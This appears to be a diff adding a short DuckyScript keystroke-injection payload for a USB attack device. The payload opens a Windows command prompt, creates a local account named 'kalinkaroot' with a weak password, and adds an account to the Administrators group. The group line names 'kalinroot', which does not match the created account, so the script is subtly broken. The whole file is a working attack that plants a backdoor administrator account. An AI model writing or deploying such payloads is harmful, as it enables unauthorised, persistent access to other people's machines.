@@ -1,0 +1,9 @@
+DELAY 1000
+GUI r
+STRING cmd
+ENTER
+DELAY 300
+STRING net user kalinkaroot Password123 /add
+ENTER
+STRING net localgroup administrators kalinroot /add
+ENTER
